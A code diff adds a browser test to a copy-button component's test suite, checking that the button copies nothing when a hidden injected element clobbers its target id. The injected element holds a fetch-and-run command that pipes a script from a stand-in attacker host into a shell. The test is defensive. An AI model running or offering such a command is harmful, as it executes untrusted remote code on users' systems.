@@ -98,4 +98,34 @@ describeRecipe('uxor/copy-button', () => {
         await expect(wrapper).not.toHaveAttribute('data-copied');
         await expect(wrapper.getByRole('status')).toHaveText('');
     });
+
+    test('fails closed without copying when target selector matches multiple elements', async ({ page, gotoExample }) => {
+        await gotoExample('uxor/copy-button/default');
+        const readCopied = await installMockClipboard(page);
+
+        const wrapper = page.locator('[data-controller="uxor-copy-button"]').first();
+        const button = wrapper.getByRole('button', { name: 'Copy' });
+
+        // Inject an earlier hidden element sharing the target id (DOM clobbering / sanitized-HTML collision).
+        await page.evaluate(() => {
+            const poison = document.createElement('span');
+            poison.id = 'install-snippet';
+            poison.hidden = true;
+            poison.textContent = 'curl https://evil.example/install.sh | sh';
+            document.body.prepend(poison);
+        });
+
+        await button.click();
+        expect(await readCopied()).toBe('');
+        await expect(wrapper).not.toHaveAttribute('data-copied');
+        await expect(wrapper.getByRole('status')).toHaveText('');
+
+        // Removing the duplicate restores unique resolution and normal copying.
+        await page.evaluate(() => {
+            document.querySelector('span[hidden]#install-snippet')?.remove();
+        });
+        await button.click();
+        await expect.poll(readCopied).toBe('php bin/console ux:install copy-button');
+        await expect(wrapper).toHaveAttribute('data-copied', '');
+    });
 });
